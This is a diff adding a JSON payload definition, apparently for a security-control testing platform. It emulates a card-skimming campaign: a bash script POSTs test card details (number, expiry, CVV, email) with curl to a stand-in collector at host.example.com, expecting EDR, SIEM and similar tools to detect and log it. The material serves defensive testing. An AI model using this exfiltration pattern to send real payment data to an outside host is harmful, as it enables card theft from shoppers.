@@ -1,0 +1,42 @@
+{
+  "command_content": "#!/bin/bash\n# Emulates a checkout page posting captured form fields to a collection endpoint.\nHOST=\"host.example.com\"\nURL=\"https://${HOST}/collect/checkout-session\"\nBODY='{\"sid\":\"checkout-emulation-0001\",\"cardholder\":\"TEST CARDHOLDER\",\"card_number\":\"4111111111111111\",\"expiry\":\"12/30\",\"cvv\":\"123\",\"email\":\"test-cardholder@example.com\"}'\necho \"[+] REQUEST=POST url=${URL}\"\nRESP=$(curl -sS -i -m 15 -X POST -H \"Content-Type: application/json\" -H \"Referer: https://${HOST}/cart/payment\" --data \"${BODY}\" \"${URL}\" 2>&1)\nRC=$?\nif [ ${RC} -eq 0 ]; then\n  echo \"[+] STATUS=$(printf '%s' \"${RESP}\" | head -n 1 | tr -d '\\r')\"\nelse\n  echo \"[+] STATUS=NO_RESPONSE curl_exit=${RC}\"\n  echo \"[+] DETAIL=$(printf '%s' \"${RESP}\" | head -c 200 | tr -d '\\r\\n')\"\nfi\necho \"[+] POST_COMPLETE=1\"\nexit 0",
+  "command_executor": "bash",
+  "payload_attack_patterns": [
+    "T1059"
+  ],
+  "payload_cleanup_command": "#!/bin/bash\necho \"[+] CLEANUP=DONE\"\nexit 0",
+  "payload_cleanup_executor": "bash",
+  "payload_description": "Sends one POST request to https://host.example.com/collect/checkout-session whose JSON body carries a fixed record under checkout-form field names (cardholder, card number, expiry, security code, email), filled with the documented test values 4111111111111111 and 123 and an example.com address, then prints the status line of the response. The campaign encrypts the captured form fields and sends them to its own collector; this step sends the same shape of record to a host outside the site so that an egress control sees it. Replace host.example.com in the command with a web host you are authorized to test.",
+  "payload_domains": [
+    {
+      "domain_color": "#389CFF",
+      "domain_name": "Endpoint"
+    }
+  ],
+  "payload_elevation_required": false,
+  "payload_execution_arch": "ALL_ARCHITECTURES",
+  "payload_expectations": [
+    "DETECTION",
+    "LOGGING"
+  ],
+  "payload_expected_security_platforms": {
+    "DETECTION": [
+      "EDR",
+      "NDR",
+      "SIEM",
+      "XDR"
+    ],
+    "LOGGING": [
+      "EDR",
+      "NDR",
+      "SIEM",
+      "XDR"
+    ]
+  },
+  "payload_external_id": "e0f61983-ad2d-54ff-9b4d-33df8654058c",
+  "payload_name": "Checkout form record posted to an outside host",
+  "payload_platforms": [
+    "Linux"
+  ],
+  "payload_type": "Command"
+}
